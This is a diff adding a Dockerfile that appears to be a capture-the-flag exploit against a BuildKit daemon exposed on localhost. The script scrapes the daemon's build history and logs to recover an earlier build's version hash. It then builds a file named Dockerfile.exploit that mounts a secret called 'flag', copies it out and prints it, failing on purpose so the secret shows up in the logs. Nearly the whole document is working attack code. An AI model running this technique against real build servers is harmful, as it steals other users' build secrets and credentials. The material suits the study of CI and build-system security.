@@ -1,0 +1,23 @@
+FROM moby/buildkit:v0.17.1-rootless
+RUN <<'EOF'
+until buildctl --addr tcp://127.0.0.1:1234 debug workers > /dev/null 2>&1; do
+  sleep 1
+done
+
+REF=$(buildctl --addr tcp://127.0.0.1:1234 debug histories | awk '$1=="COMPLETE" {print $2, $3}' | sort -k2 | head -1 | awk '{print $1}')
+BUILD_VERSION=$(buildctl --addr tcp://127.0.0.1:1234 debug logs $REF 2>/dev/null | grep -oE 'echo [a-f0-9]{40}' | grep -oE '[a-f0-9]{40}')
+
+cat > /tmp/Dockerfile.exploit << EODOCKERFILE
+FROM alpine:3.23.3
+RUN echo ${BUILD_VERSION} > /tmp/version
+RUN --mount=type=secret,id=flag cp /run/secrets/flag /flag.txt
+RUN cat /flag.txt; false
+EODOCKERFILE
+
+buildctl --addr tcp://127.0.0.1:1234 build \
+  --frontend dockerfile.v0 \
+  --local context=/tmp \
+  --local dockerfile=/tmp \
+  --opt filename=Dockerfile.exploit \
+  --progress plain; false
+EOF
